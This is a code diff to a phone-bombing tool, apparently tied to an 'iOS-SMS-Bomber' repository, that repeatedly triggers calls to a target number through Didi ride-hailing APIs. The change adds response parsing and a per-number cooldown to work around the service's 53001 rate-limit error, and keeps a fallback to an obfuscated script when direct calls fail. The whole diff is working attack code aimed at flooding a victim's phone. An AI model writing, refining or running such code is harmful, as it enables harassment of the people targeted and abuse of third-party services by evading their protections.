@@ -59,6 +59,7 @@ APIS_REMOTE = "https://raw.githubusercontent.com/Mianyang1999/iOS-SMS-Bomber/mai
 RUNNING = {"v": False, "stop": False, "sse_resp": None}
 BUF = []
 _lock = threading.Lock()
+CALL_COOL = {}  # phone -> 下次允许拨打的 unix 时间戳（同号冷却，防 53001）
 
 
 def load_api_pool():
@@ -294,7 +295,8 @@ def run_script(path, name, prefill, sink):
 
 
 def call_api(item, phone, timeout=15):
-    """按 apis_track 同格式条目直接 urllib 发起一次呼叫。返回 (ok, code)。"""
+    """按 apis_track 同格式条目直接 urllib 发起一次呼叫。
+    返回 (ok, code, msg, rate_limited)；ok = HTTP 2xx 且业务 errno==0。"""
     import urllib.parse
 
     method = (item.get("method") or "GET").upper()
@@ -319,15 +321,31 @@ def call_api(item, phone, timeout=15):
         data = bs.replace("{phone}", phone).replace("{target}", phone).encode("utf-8")
         hdrs.setdefault("Content-Type", "application/x-www-form-urlencoded")
     code = 0
+    body_text = ""
     try:
         req = urllib.request.Request(url, data=data, headers=hdrs, method=method)
         with urllib.request.urlopen(req, timeout=timeout) as resp:
             code = resp.status
+            body_text = resp.read().decode("utf-8", "ignore")
     except urllib.error.HTTPError as he:
         code = he.code
+        try:
+            body_text = he.read().decode("utf-8", "ignore")
+        except Exception:
+            pass
     except Exception:
         code = 0
-    return (200 <= code < 300), code
+    errno = None
+    msg = ""
+    try:
+        j = json.loads(body_text)
+        errno = j.get("errno")
+        msg = str(j.get("prompt") or j.get("error") or "")
+    except Exception:
+        pass
+    ok = (200 <= code < 300) and (errno == 0)
+    rate_limited = (errno == 53001)
+    return ok, code, msg, rate_limited
 
 
 def local_track(phone, ui):
@@ -373,28 +391,53 @@ def local_track(phone, ui):
                 time.sleep(0.25)
 
     def dd_loop():
-        """电话：每 60 秒打一个（进线占用 60s，间隔 0），直到 stop。
-        优先直连 CALL_APIS（滴滴接口），失败才回退混淆脚本。"""
+        """电话：每 60 秒打一个。优先直连 CALL_APIS（滴滴接口），
+        成功/频控进入 55s 同号冷却；仅网络失败才回退混淆脚本。"""
         CALL_GAP = 60  # 电话进线占用约 60s，紧贴 60s 节拍打下一个
+        COOL = 55  # 成功/频控后的同号冷却秒数（与 CALL_GAP 对齐，防 53001）
         n = 0
         while not RUNNING["stop"]:
             n += 1
             t0 = time.time()
-            sent = False
-            for item in CALL_APIS:
-                ok, code = call_api(item, phone)
+            next_at = CALL_COOL.get(phone, 0)
+            if time.time() < next_at:
+                left = int(next_at - time.time()) + 1
                 ui("window.appendNativeResult(%s, %s, %s)" % (
-                    json.dumps("电话#%d·滴滴接口 → HTTP %s %s" % (n, code if code else "网络失败", "✅" if ok else "❌"), ensure_ascii=False),
-                    "true" if ok else "false",
+                    json.dumps("电话#%d ⏳ 频控/冷却，%ds 后重试" % (n, left), ensure_ascii=False),
+                    "false",
                     json.dumps(phone, ensure_ascii=False)))
-                if ok:
-                    sent = True
-                    break
-            if not sent:
-                ui("window.appendNativeResult(%s, %s, %s)" % (
-                    json.dumps("电话#%d 回退脚本 → 混淆脚本" % n, ensure_ascii=False), "false",
-                    json.dumps(phone, ensure_ascii=False)))
-                run_script(DD, "滴滴电话", pf(DD_ANSWERS), lambda ln: None)
+            else:
+                sent = False
+                was_limited = False
+                for item in CALL_APIS:
+                    ok, code, msg, limited = call_api(item, phone)
+                    if ok:
+                        CALL_COOL[phone] = time.time() + COOL
+                        ui("window.appendNativeResult(%s, %s, %s)" % (
+                            json.dumps("电话#%d·滴滴接口 → HTTP %s ✅ %s%s" % (
+                                n, code, phone, (" · " + msg[:24]) if msg else ""), ensure_ascii=False),
+                            "true",
+                            json.dumps(phone, ensure_ascii=False)))
+                        sent = True
+                        break
+                    if limited:
+                        CALL_COOL[phone] = time.time() + COOL
+                        ui("window.appendNativeResult(%s, %s, %s)" % (
+                            json.dumps("电话#%d·滴滴接口 → HTTP %s ⏳ 频控，%ds 后重试" % (n, code, COOL), ensure_ascii=False),
+                            "false",
+                            json.dumps(phone, ensure_ascii=False)))
+                        was_limited = True
+                        break
+                    ui("window.appendNativeResult(%s, %s, %s)" % (
+                        json.dumps("电话#%d·滴滴接口 → HTTP %s ❌ %s%s" % (
+                            n, code if code else "网络失败", phone, (" · " + msg[:24]) if msg else ""), ensure_ascii=False),
+                        "false",
+                        json.dumps(phone, ensure_ascii=False)))
+                if not sent and not was_limited:
+                    ui("window.appendNativeResult(%s, %s, %s)" % (
+                        json.dumps("电话#%d 回退脚本 → 混淆脚本" % n, ensure_ascii=False), "false",
+                        json.dumps(phone, ensure_ascii=False)))
+                    run_script(DD, "滴滴电话", pf(DD_ANSWERS), lambda ln: None)
             wait = max(0.0, CALL_GAP - (time.time() - t0))
             for _ in range(int(wait * 2)):
                 if RUNNING["stop"]:
